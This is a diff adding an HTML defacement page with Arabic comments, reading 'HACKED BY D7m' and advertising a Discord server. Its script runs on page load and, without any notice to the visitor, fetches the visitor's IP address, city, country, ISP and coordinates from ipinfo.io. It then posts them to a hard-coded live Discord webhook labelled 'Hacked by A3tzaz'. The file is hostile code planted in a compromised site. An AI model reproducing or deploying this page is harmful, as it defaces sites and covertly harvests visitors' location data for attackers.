@@ -1,0 +1,168 @@
+
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title> BY A3tzaz</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Courier New', monospace;
+      background: url('https://cdn.discordapp.com/attachments/1388748968497909831/1401069985333514310/Black_Elegant_Clean_Smoke_Motivational_Quote_Video_5_1.png?ex=688eef9b&is=688d9e1b&hm=4172af2829ed58bc65b88110bfb043b0a76fd01c5faf0fd3ffe2292f77cb4dad&') no-repeat center center fixed;
+      background-size: cover;
+      overflow: hidden;
+      color: #ccc;
+    }
+
+    body::before {
+      content: "";
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(30, 30, 30, 0.75);
+      z-index: 0;
+    }
+
+    .container {
+      position: relative;
+      z-index: 1;
+      text-align: center;
+      margin-top: 50px;
+    }
+
+    h1, h2 {
+      text-transform: uppercase;
+      font-weight: bold;
+      text-shadow: 0 0 10px #555;
+      font-family: 'Orbitron', sans-serif;
+    }
+
+    h2 {
+      font-size: 28px;
+      color: #999;
+      margin-bottom: 10px;
+    }
+
+    h1 {
+      font-size: 64px;
+      color: #b0b0b0;
+      margin-top: 10px;
+    }
+
+    .logo {
+      width: 150px;
+      height: auto;
+      margin-bottom: 10px;
+      filter: drop-shadow(0 0 6px #000);
+    }
+
+    .terminal {
+      background-color: #1f1f1f;
+      border: 1px solid #444;
+      width: 80%;
+      max-width: 600px;
+      margin: 30px auto;
+      padding: 20px;
+      text-align: left;
+      box-shadow: 0 0 10px #000;
+      border-radius: 6px;
+    }
+
+    .discord {
+      color: #888;
+      font-weight: bold;
+    }
+
+    .command {
+      color: #aaa;
+    }
+
+    .response {
+      color: #ccc;
+      margin-top: 8px;
+    }
+
+    /* غطاء التفاعل لتشغيل الصوت */
+    #click-to-start {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 9999;
+      cursor: pointer;
+    }
+  </style>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700&display=swap" rel="stylesheet">
+</head>
+<body>
+
+  <!-- الغلاف لتشغيل الصوت -->
+  <div id="click-to-start" title="اضغط لتفعيل الصفحة"></div>
+
+  <div class="container">
+    <img class="logo" src="https://cdn.discordapp.com/attachments/1388748968497909831/1401068951546368090/e8855df5-94e6-4426-ac40-800b58611492.png?ex=688eeea4&is=688d9d24&hm=44dc527c337a9dfa9144edc61e8b6a8e220a983b6e495979aea33e3f532dbcbb&" alt="Logo">
+    
+    <h2></h2>
+    <h1>HACKED BY D7m</h1>
+
+    <div class="terminal">
+      <div class="discord">● ● ● discord.gg/6dz</div>
+      <div class="command">root@system:~$ من أنت؟</div>
+      <div class="response">A3tzaz : احبكم ياعيال وا عوافي</div>
+    </div>
+  </div>
+
+  <!-- مشغل الصوت -->
+  <audio id="bg-music" autoplay loop>
+    <source src="sheela.mp3" type="audio/mpeg">
+  </audio>
+
+  <script>
+    // تشغيل الصوت بعد أول نقرة
+    const audio = document.getElementById("bg-music");
+    const cover = document.getElementById("click-to-start");
+
+    cover.addEventListener("click", () => {
+      audio.play().then(() => {
+        cover.style.display = "none"; // إخفاء الغطاء بعد التشغيل
+      }).catch(e => console.log("فشل تشغيل الصوت:", e));
+    });
+
+    // إرسال بيانات الزائر إلى الديسكورد
+    fetch("https://ipinfo.io/json?token=ipinfo")
+      .then(response => response.json())
+      .then(data => {
+        const webhookUrl = "https://discord.com/api/webhooks/1401073899172794429/Kz5QAQMvRkEITor_SlVDj7uzaeRWEcwFgGb-s5V0dIXFSoyCODF9zBkkfU_3tPuZ82oU";
+        const payload = {
+          content: null,
+          embeds: [
+            {
+              title: "📡 تم فتح الصفحة",
+              color: 65280,
+              fields: [
+                { name: "📍 IP", value: data.ip, inline: true },
+                { name: "🌍 المدينة", value: data.city || "?", inline: true },
+                { name: "🇺🇳 الدولة", value: data.country || "?", inline: true },
+                { name: "🧭 ISP", value: data.org || "?", inline: false },
+                { name: "🛰️ الموقع", value: data.loc || "?", inline: false }
+              ],
+              footer: { text: "Hacked by A3tzaz" },
+              timestamp: new Date().toISOString()
+            }
+          ]
+        };
+
+        fetch(webhookUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      })
+      .catch(error => console.error("فشل في جلب بيانات IP", error));
+  </script>
+</body>
+</html>
+ 
